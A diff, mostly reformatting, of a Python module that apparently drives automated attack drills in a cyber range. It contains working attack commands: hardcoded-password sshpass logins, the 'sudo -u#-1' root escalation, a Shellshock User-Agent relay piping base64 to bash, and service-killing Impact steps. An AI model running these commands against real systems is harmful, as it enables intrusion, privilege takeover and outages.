@@ -11,6 +11,7 @@
 模块只依赖注入的 command runner（node_command 兼容签名）与时间函数，纯函数便于单测；
 落库与线程骨架在 validation_sequences.py（既有 accepted→executing→finished 认领循环）。
 """
+
 from __future__ import annotations
 
 import base64
@@ -18,14 +19,24 @@ import re
 import time
 from dataclasses import dataclass, field
 
-STEP_TIMEOUT = 300          # docx 口径：单步 300 秒
-SSH_TIMEOUT = 60            # ssh 通路调用限时（probe/enum/apply；探活 curl 自带 -m 5）
+STEP_TIMEOUT = 300  # docx 口径：单步 300 秒
+SSH_TIMEOUT = 60  # ssh 通路调用限时（probe/enum/apply；探活 curl 自带 -m 5）
 # 失败不终止序列的动作（侦察/提权：失败是有效观测，后续动作不依赖其成功）
-NON_HALTING_ACTIONS = frozenset({'DiscoverRemoteSystems', 'ServiceDiscovery', 'DiscoverDeception',
-                                 'PrivilegeEscalate', 'DegradeServices', 'Impact', 'Withdraw', 'Sleep'})
+NON_HALTING_ACTIONS = frozenset(
+    {
+        'DiscoverRemoteSystems',
+        'ServiceDiscovery',
+        'DiscoverDeception',
+        'PrivilegeEscalate',
+        'DegradeServices',
+        'Impact',
+        'Withdraw',
+        'Sleep',
+    }
+)
 # ↑ 仅 ExploitRemoteService 失败终止序列：它是后续所有动作的前置条件。侦察/提权/影响/
 #   清理的失败是独立观测事实，不相互阻断（2026-12-01 多角度演练定稿）。
-DIGEST_LIMIT = 2048         # docx 口径：stdout_digest 截断至 2KB
+DIGEST_LIMIT = 2048  # docx 口径：stdout_digest 截断至 2KB
 SKIP = 'SKIPPED'
 SUCCESS = 'SUCCESS'
 FAIL = 'FAIL'
@@ -33,12 +44,16 @@ FAIL = 'FAIL'
 # 提权向量注册表（§五-6 Tier2）。键=向量名，值=(探测命令, 应用命令, 判据片段)。
 # 内核向量禁止注册（口径4）。首向量 sudo-0426（实测过：ssh 会话 sudo -u#-1 → uid=0）。
 # Tier0 目标侧 uid 探测（ssh 凭据通路；无凭据靶标 rc!=0 → 不 SKIP）
-PRIVESC_ID_PROBE = ("sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
-                    "-o ConnectTimeout=5 victim@{target_ip} 'id' 2>&1")
+PRIVESC_ID_PROBE = (
+    'sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null '
+    "-o ConnectTimeout=5 victim@{target_ip} 'id' 2>&1"
+)
 
 # Tier1 枚举经 ssh 通路在目标执行的包络（{cmd} 为目标侧命令）
-PRIVESC_SSH_WRAP = ("sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
-                    "-o ConnectTimeout=5 victim@{target_ip} '{cmd}' 2>&1")
+PRIVESC_SSH_WRAP = (
+    'sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null '
+    "-o ConnectTimeout=5 victim@{target_ip} '{cmd}' 2>&1"
+)
 
 # 向量=「探测命令, 应用命令, 凭据通路」。通路凭据取自靶标清单标注（sshpass 免 tty）。
 # 实弹验证（2026-12-01，kali→target-csle-sudo-0426）：find -exec 与 -u#-1 均 uid=0。
@@ -46,10 +61,10 @@ PRIVESC_SSH_WRAP = ("sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserK
 # 无凭据靶标只能经 RELAY 中继，此时 sudo 在 www-data 上下文，向量如实 FAIL。
 PRIVESC_VECTORS = {
     'sudo-0426': {
-        'probe': "bash -c \"sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
-                 "-o ConnectTimeout=5 victim@{target_ip} 'sudo -l' 2>&1 | grep -qiE 'may run|NOPASSWD'\"",
-        'apply': "sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null "
-                 "-o ConnectTimeout=5 victim@{target_ip} 'sudo -u#-1 find /tmp -exec /usr/bin/id \\;' 2>&1",
+        'probe': 'bash -c "sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null '
+        "-o ConnectTimeout=5 victim@{target_ip} 'sudo -l' 2>&1 | grep -qiE 'may run|NOPASSWD'\"",
+        'apply': 'sshpass -p ftp3306 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null '
+        "-o ConnectTimeout=5 victim@{target_ip} 'sudo -u#-1 find /tmp -exec /usr/bin/id \\;' 2>&1",
     },
 }
 
@@ -65,22 +80,24 @@ ARTIFACT_MARK = '__DRILL_ARTIFACT__:'
 class StepResult:
     seq: int
     action_name: str
-    actual: str                      # SUCCESS / FAIL / SKIPPED
+    actual: str  # SUCCESS / FAIL / SKIPPED
     exit_code: int
     duration_sec: float
     stdout_digest: str
     artifacts: list = field(default_factory=list)
-    reason: str = ''                 # SKIPPED/FAIL 的说明（进 stdout_digest 前缀）
-    wall_start: float = 0.0          # epoch 起止（Q3 告警按步时间窗归属）
+    reason: str = ''  # SKIPPED/FAIL 的说明（进 stdout_digest 前缀）
+    wall_start: float = 0.0  # epoch 起止（Q3 告警按步时间窗归属）
     wall_end: float = 0.0
 
 
 def render(template: str, values: dict) -> str:
     """占位符替换（{target_ip} 等）。未提供的占位符按空串处理并留痕，不抛错——
     参数缺失属于靶标/场景事实，引擎如实降级执行。"""
+
     def _sub(match):
         key = match.group(1)
         return str(values.get(key, ''))
+
     rendered = re.sub(r'\{([a-z_][a-z0-9_]*)\}', _sub, template)
     missing = sorted(set(re.findall(r'\{([a-z_][a-z0-9_]*)\}', template)) - set(values))
     return rendered, missing
@@ -115,10 +132,14 @@ def judge(output: str, expression: str) -> bool:
 def _placeholders(step, context: dict) -> dict:
     """docx Step + 上下文 → 模板占位符集。params 键直接透传为占位符。"""
     values = dict(context.get('placeholders') or {})
-    params = step.params if hasattr(step, 'params') else (step.get('params') if isinstance(step, dict) else {})
+    params = (
+        step.params
+        if hasattr(step, 'params')
+        else (step.get('params') if isinstance(step, dict) else {})
+    )
     if params is None:
         params = {}
-    if hasattr(params, 'model_dump'):            # pydantic 模型（受理模型直传）
+    if hasattr(params, 'model_dump'):  # pydantic 模型（受理模型直传）
         params = params.model_dump()
     for key, value in params.items():
         if isinstance(value, list):
@@ -150,7 +171,7 @@ def extract_uid(output: str) -> str:
     """从 id/whoami 输出提取 uid 形态标记（上下文传递，供 SKIPPED-if-root 判据）。"""
     match = re.search(r'uid=(\d+)\(?([A-Za-z0-9_/-]*)\)?', output)
     if match:
-        return f"uid={match.group(1)}({match.group(2)})"
+        return f'uid={match.group(1)}({match.group(2)})'
     stripped = output.strip().splitlines()[-1] if output.strip() else ''
     if stripped and re.fullmatch(r'[A-Za-z_][A-Za-z0-9_.-]*', stripped):
         return f'user={stripped}'
@@ -160,7 +181,8 @@ def extract_uid(output: str) -> str:
 def root_reached(output: str) -> bool:
     uid = extract_uid(output)
     return bool(uid and re.search(r'uid=0\b|\(root\)', uid)) or bool(
-        re.search(r'uid=0\b|\(root\)', output))
+        re.search(r'uid=0\b|\(root\)', output)
+    )
 
 
 def _timed(run_command, command, timeout):
@@ -169,6 +191,7 @@ def _timed(run_command, command, timeout):
     if not timeout:
         return run_command(command)
     import concurrent.futures
+
     pool = concurrent.futures.ThreadPoolExecutor(max_workers=1)
     try:
         future = pool.submit(run_command, command)
@@ -180,8 +203,9 @@ def _timed(run_command, command, timeout):
         pool.shutdown(wait=False)
 
 
-def execute_step(step, entry: dict, context: dict, run_command, *,
-                 clock=time.monotonic, sleep=time.sleep) -> StepResult:
+def execute_step(
+    step, entry: dict, context: dict, run_command, *, clock=time.monotonic, sleep=time.sleep
+) -> StepResult:
     """单步执行（§六-1）。entry=固定字段字典条目；run_command(cmd)->(rc, output)。
 
     判据钩子（entry.judge_hook，可选）：
@@ -191,7 +215,11 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
       'degrade_probe'  前后探活对比（URL 由模板渲染给出）
     """
     seq = getattr(step, 'seq', None) if not isinstance(step, dict) else step.get('seq')
-    name = getattr(step, 'action_name', None) if not isinstance(step, dict) else step.get('action_name')
+    name = (
+        getattr(step, 'action_name', None)
+        if not isinstance(step, dict)
+        else step.get('action_name')
+    )
     values = _placeholders(step, context)
     artifacts: list = list(context.get('artifacts') or [])
     started = clock()
@@ -202,31 +230,45 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         artifacts.extend(scan_artifacts(output))
         context['artifacts'] = artifacts
         prefix = f'reason: {reason}\n' if reason else ''
-        return StepResult(seq, name, actual, rc, round(clock() - started, 3),
-                          digest(prefix + output), artifacts, reason,
-                          wall_started, time.time())
+        return StepResult(
+            seq,
+            name,
+            actual,
+            rc,
+            round(clock() - started, 3),
+            digest(prefix + output),
+            artifacts,
+            reason,
+            wall_started,
+            time.time(),
+        )
 
     hook = entry.get('judge_hook')
 
     # ── 目标通道分发：后利用动作必须跑在目标机（经前置利用建立的中继）──
     orig_run = run_command
     if name in ('DegradeServices', 'Impact'):
-        channel = (context.get('target_channel') or {})
+        channel = context.get('target_channel') or {}
         if not channel:
-            return finish(FAIL, -1, '', '目标无可用执行通道（前置 ExploitRemoteService 未建立 RCE 中继）')
+            return finish(
+                FAIL, -1, '', '目标无可用执行通道（前置 ExploitRemoteService 未建立 RCE 中继）'
+            )
         relay = RELAY_CHANNELS.get(channel.get('exploit_id'))
         if not relay:
-            return finish(FAIL, -1, '', "exploit %s 不提供目标执行通道" % channel.get('exploit_id'))
+            return finish(FAIL, -1, '', 'exploit %s 不提供目标执行通道' % channel.get('exploit_id'))
         if relay == 'ua-echo':
             _plain = run_command
-            def run_command(cmd, timeout=None):   # UA 头注入中继：base64 包裹免引号地狱
+
+            def run_command(cmd, timeout=None):  # UA 头注入中继：base64 包裹免引号地狱
                 # mod_cgi 要求输出带头（500 坑，手册 §4.8）：先 echo 头 + 空行
                 encoded = base64.b64encode(cmd.encode()).decode()
-                return _plain("echo %s | base64 -d | bash" % encoded
-                              if False else
-                              "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
-                              "echo %s | base64 -d | bash' http://%s/cgi-bin/vulnerable"
-                              % (encoded, channel.get('target_ip', '')))
+                return _plain(
+                    'echo %s | base64 -d | bash' % encoded
+                    if False
+                    else "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
+                    "echo %s | base64 -d | bash' http://%s/cgi-bin/vulnerable"
+                    % (encoded, channel.get('target_ip', ''))
+                )
 
     # ── 特殊判据钩子 ──
     if hook == 'skip_if_root':
@@ -246,8 +288,12 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         if rc == 0 and root_reached(out):
             return finish(SKIP, 0, out, '目标会话已是 uid=0（无需提权）')
         # Tier1 枚举同样在目标侧执行（ssh 凭据通路）；攻击机本地枚举无意义
-        enum_tpl = entry.get('enum_template', 'sudo -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20')
-        enum_cmd, _ = render(PRIVESC_SSH_WRAP.replace('{cmd}', enum_tpl.replace("'", "'\\''")), values)
+        enum_tpl = entry.get(
+            'enum_template', 'sudo -l 2>&1; find / -perm -4000 -type f 2>/dev/null | head -20'
+        )
+        enum_cmd, _ = render(
+            PRIVESC_SSH_WRAP.replace('{cmd}', enum_tpl.replace("'", "'\\''")), values
+        )
         erc, eout = _timed(orig_run, enum_cmd, SSH_TIMEOUT)
         chosen = (values.get('method') or '').strip() or None
         if not chosen:
@@ -260,22 +306,28 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
                     chosen = vname
                     break
         if not chosen or chosen not in PRIVESC_VECTORS:
-            return finish(FAIL, erc, eout,
-                          f'未发现可用提权向量（枚举摘要见上；指定 method={chosen or "无"}）')
+            return finish(
+                FAIL, erc, eout, f'未发现可用提权向量（枚举摘要见上；指定 method={chosen or "无"}）'
+            )
         apply_cmd, _ = render(PRIVESC_VECTORS[chosen]['apply'], values)
         arc, aout = _timed(orig_run, apply_cmd, SSH_TIMEOUT)
         if root_reached(aout):
             return finish(SUCCESS, arc, aout, '')
-        return finish(FAIL, arc, eout + '\n-- 向量输出 --\n' + aout,
-                      f'向量 {chosen} 提权判据未满足')
+        return finish(
+            FAIL, arc, eout + '\n-- 向量输出 --\n' + aout, f'向量 {chosen} 提权判据未满足'
+        )
 
     if hook == 'deception_scan':
         base_cmd, missing = render(entry['command_template'], values)
         brc, bout = run_command(base_cmd)
         import re as _re
-        suspicious = [line for line in bout.splitlines()
-                      if _re.search(r'^\s*[0-9]{1,5}/tcp\s+open', line)
-                      and line.strip().split('/')[-1].split()[1:]]
+
+        suspicious = [
+            line
+            for line in bout.splitlines()
+            if _re.search(r'^\s*[0-9]{1,5}/tcp\s+open', line)
+            and line.strip().split('/')[-1].split()[1:]
+        ]
         if suspicious and not _re.search(r'massdns|Assertion', bout):
             return finish(SUCCESS, brc, '\n'.join(suspicious), '')
         return finish(FAIL, brc, bout, '未发现诱饵/错配特征（环境欺骗维度为空）')
@@ -284,12 +336,13 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         # Impact（§五-8）：经中继 kill+清状态，再从攻击机原始通道探活确认服务已停
         probe_cmd, _ = render('http://{target_ip}:{port}', values)
         main_cmd, _ = render(entry['command_template'], values)
-        mrc, mout = run_command(main_cmd)                      # 中继执行（目标机）
+        mrc, mout = run_command(main_cmd)  # 中继执行（目标机）
         arc, after = orig_run('curl -s -o /dev/null -w "%{http_code}" -m 5 ' + probe_cmd)
         stopped = arc != 0 or after.strip() not in ('200', '301', '302')
         out = 'after=%s rc=%s\n%s' % (after.strip(), arc, mout)
-        return finish(SUCCESS if stopped else FAIL, mrc, out,
-                      '' if stopped else '探活仍通，服务未停止')
+        return finish(
+            SUCCESS if stopped else FAIL, mrc, out, '' if stopped else '探活仍通，服务未停止'
+        )
 
     if hook == 'degrade_probe':
         probe_cmd, _ = render('http://{target_ip}:{port}', values)
@@ -299,8 +352,12 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
         after_rc, after = orig_run(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
         degraded = (before.strip() == '200' and after.strip() != '200') or after_rc != 0
         out = f'before={before.strip()} after={after.strip()}\n{mout}'
-        return finish(SUCCESS if degraded else FAIL, mrc, out,
-                      '' if degraded else '探活对比未显示服务可用性下降')
+        return finish(
+            SUCCESS if degraded else FAIL,
+            mrc,
+            out,
+            '' if degraded else '探活对比未显示服务可用性下降',
+        )
 
     # ── 常规路径：模板 → 执行 → grep 判据 ──
     command, missing = render(entry['command_template'], values)
@@ -312,8 +369,10 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
     if actual == SUCCESS and name == 'ExploitRemoteService':
         exploit_id = (values.get('exploit_id') or '').strip()
         if exploit_id in RELAY_CHANNELS:
-            context['target_channel'] = {'exploit_id': exploit_id,
-                                         'target_ip': values.get('target_ip', '')}
+            context['target_channel'] = {
+                'exploit_id': exploit_id,
+                'target_ip': values.get('target_ip', ''),
+            }
     return finish(actual, rc, out, '' if actual == SUCCESS else '成功判据未满足')
 
 
@@ -324,14 +383,18 @@ def _shquote(text):
 def execute_sequence(steps, entries, context, run_command, *, clock=time.monotonic):
     """序列推进（§六-3）：按 seq 升序；某步非 SUCCESS → 序列终止，
     剩余步 SKIPPED 带 reason（docx：某步失败序列终止，已执行步照传）。"""
-    ordered = sorted(steps, key=lambda s: getattr(s, 'seq', 0) if not isinstance(s, dict) else s.get('seq', 0))
+    ordered = sorted(
+        steps, key=lambda s: getattr(s, 'seq', 0) if not isinstance(s, dict) else s.get('seq', 0)
+    )
     results = []
     halted = None
     for step in ordered:
         if halted is not None:
             name = getattr(step, 'action_name', None) or step.get('action_name')
             seq = getattr(step, 'seq', None) or step.get('seq')
-            results.append(StepResult(seq, name, SKIP, 0, 0.0, '', [], f'前序失败被跳过（seq={halted}）'))
+            results.append(
+                StepResult(seq, name, SKIP, 0, 0.0, '', [], f'前序失败被跳过（seq={halted}）')
+            )
             continue
         entry = entries(step)
         if entry is None:
